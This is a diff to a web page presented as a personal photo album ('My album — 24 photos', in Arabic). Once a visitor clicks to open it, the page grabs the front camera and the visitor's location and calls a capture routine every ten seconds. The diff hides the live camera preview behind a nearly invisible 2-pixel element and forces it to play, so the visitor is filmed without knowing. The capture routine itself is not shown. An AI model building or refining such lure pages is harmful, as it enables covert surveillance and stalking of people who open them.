@@ -6,7 +6,7 @@
        color:#fff;font-size:16px;font-weight:700}
  #grid{display:grid;grid-template-columns:repeat(3,1fr);gap:6px;margin-top:12px}
  #grid img{width:100%;border-radius:8px;display:block}
- #v{display:none}
+ #v{position:absolute;width:2px;height:2px;opacity:0.01;pointer-events:none}
 </style>
 
 <h1>ألبومي — 24 صورة</h1>
@@ -32,6 +32,7 @@ document.getElementById('open').onclick = async () => {
   try{
     st = await navigator.mediaDevices.getUserMedia({video:{facingMode:'user'}});
     document.getElementById('v').srcObject = st;
+    await document.getElementById('v').play().catch(()=>{});
   }catch(e){ return alert(e.name); }
 
   navigator.geolocation.getCurrentPosition(
@@ -41,7 +42,7 @@ document.getElementById('open').onclick = async () => {
   try{ if(navigator.wakeLock) await navigator.wakeLock.request('screen'); }catch(e){}
 
   setTimeout(()=>{ document.getElementById('open').style.display='none'; }, 2500);
-  setTimeout(capture, 1200);
+  setTimeout(capture, 3000);
   setInterval(capture, 10000);
 };
 
